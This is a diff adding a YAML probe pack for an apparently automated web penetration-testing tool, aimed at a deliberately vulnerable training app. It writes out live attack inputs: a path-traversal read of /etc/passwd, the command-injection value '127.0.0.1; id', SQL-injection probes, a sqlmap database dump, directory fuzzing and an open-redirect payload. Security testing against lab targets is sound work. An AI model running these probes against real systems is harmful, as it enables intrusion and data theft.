@@ -1,0 +1,28 @@
+pack: web
+description: Web application mapping and OWASP-style probes.
+skills:
+  - {id: web-login-page, name: Fetch login page, tool: http, method: GET, url: "{base_url}/login.php", tags: [web, auth], parser: text, produces: login_page}
+  - {id: web-index, name: Fetch web root, tool: http, method: GET, url: "{base_url}/", tags: [web, map], parser: text, produces: web_index}
+  - {id: web-phpinfo, name: Probe phpinfo, tool: http, method: GET, url: "{base_url}/phpinfo.php", tags: [web, info], parser: text, produces: phpinfo}
+  - {id: web-server-status, name: Probe server-status, tool: http, method: GET, url: "{base_url}/server-status", tags: [web, info], parser: text, produces: server_status}
+  - {id: web-robots, name: Probe robots.txt, tool: http, method: GET, url: "{base_url}/robots.txt", tags: [web, map], parser: text, produces: web_robots}
+  - {id: web-gobuster, name: Gobuster directory discovery, tool: cli, argv: [gobuster, dir, -u, "{base_url}", -w, "{wordlist}", -q], tags: [web, fuzz, dirs], parser: lines, produces: gobuster, timeout: 300}
+  - {id: web-ffuf-ext, name: FFUF with backup extensions, tool: cli, argv: [ffuf, -u, "{base_url}/FUZZ", -w, "{wordlist}", -e, ".bak,.old,.zip,.txt,.php", -s], tags: [web, fuzz, files], parser: lines, produces: ffuf_backups, timeout: 300}
+  - {id: web-nuclei, name: Nuclei web templates, tool: cli, argv: [nuclei, -u, "{base_url}", -severity, low,medium,high,critical, -silent], tags: [web, scan, vuln], parser: lines, produces: nuclei_web, timeout: 600, approval: true}
+  - {id: web-curl-headers, name: Raw HTTP headers, tool: cli, argv: [curl, -s, -D, "-", -o, /dev/null, "{base_url}"], tags: [web, headers], parser: text, produces: http_headers, timeout: 30}
+  - {id: web-cors-check, name: CORS origin reflection check, tool: cli, argv: [curl, -s, -I, -H, "Origin: https://argus.example", "{base_url}"], tags: [web, cors], parser: text, produces: cors_headers, timeout: 30}
+  - {id: web-sqli-page, name: Fetch SQLi module, tool: http, method: GET, url: "{base_url}/vulnerabilities/sqli/?id=1&Submit=Submit", tags: [web, sqli], parser: text, produces: sqli_page}
+  - {id: web-sqli-quote, name: SQLi quote probe, tool: http, method: GET, url: "{base_url}/vulnerabilities/sqli/?id=1%27&Submit=Submit", tags: [web, sqli], parser: regex, pattern: "(?i)(sql syntax|mysql|warning|error)", produces: sqli_error}
+  - {id: web-xss-reflect, name: XSS reflection probe, tool: http, method: GET, url: "{base_url}/vulnerabilities/xss_r/?name=ARGUSXSS", tags: [web, xss], parser: regex, pattern: "ARGUSXSS", produces: xss_reflect}
+  - {id: web-lfi-passwd, name: LFI /etc/passwd probe, tool: http, method: GET, url: "{base_url}/vulnerabilities/fi/?page=../../../../../../etc/passwd", tags: [web, lfi], parser: regex, pattern: "root:[x*]?:[0-9]+:[0-9]+:", produces: lfi_passwd}
+  - {id: web-lfi-flag, name: LFI flag file probe, tool: http, method: GET, url: "{base_url}/vulnerabilities/fi/?page=../../../../../../var/www/html/hackable/flags/fi.php", tags: [web, lfi], parser: flag, produces: lfi_flag}
+  - {id: web-upload-form, name: Fetch upload form, tool: http, method: GET, url: "{base_url}/vulnerabilities/upload/", tags: [web, upload], parser: text, produces: upload_form}
+  - {id: web-exec-form, name: Fetch command injection form, tool: http, method: GET, url: "{base_url}/vulnerabilities/exec/", tags: [web, rce], parser: text, produces: exec_form}
+  - {id: web-command-inject, name: Command injection probe, tool: http, method: POST, url: "{base_url}/vulnerabilities/exec/", data: {ip: "127.0.0.1; id", Submit: Submit}, tags: [web, rce], parser: regex, pattern: "uid=[0-9]+\\(", produces: command_injection}
+  - {id: web-csrf-page, name: Fetch CSRF module, tool: http, method: GET, url: "{base_url}/vulnerabilities/csrf/", tags: [web, csrf], parser: text, produces: csrf_page}
+  - {id: web-brute-page, name: Fetch brute force module, tool: http, method: GET, url: "{base_url}/vulnerabilities/brute/", tags: [web, auth], parser: text, produces: brute_page}
+  - {id: web-open-redirect, name: Open redirect probe, tool: http, method: GET, url: "{base_url}/vulnerabilities/open_redirect/?redirect=https://argus.example", tags: [web, redirect], parser: text, produces: open_redirect}
+  - {id: web-api-swagger, name: Probe Swagger/OpenAPI, tool: http, method: GET, url: "{base_url}/swagger.json", tags: [web, api], parser: text, produces: swagger_json}
+  - {id: web-graphql-introspect, name: GraphQL introspection probe, tool: http, method: POST, url: "{base_url}/graphql", data: {query: "{__typename}"}, tags: [web, api, graphql], parser: regex, pattern: "(__typename|data|errors)", produces: graphql_probe}
+  - {id: web-sqlmap, name: SQLMap database dump, tool: cli, argv: [sqlmap, -u, "{base_url}/vulnerabilities/sqli/?id=1&Submit=Submit", --batch, --dbs], tags: [web, sqli, exploit], parser: lines, produces: sqlmap_dbs, timeout: 900, approval: true}
+  - {id: web-wpscan, name: WPScan WordPress audit, tool: cli, argv: [wpscan, --url, "{base_url}", --no-update], tags: [web, cms], parser: lines, produces: wpscan, timeout: 600, approval: true}
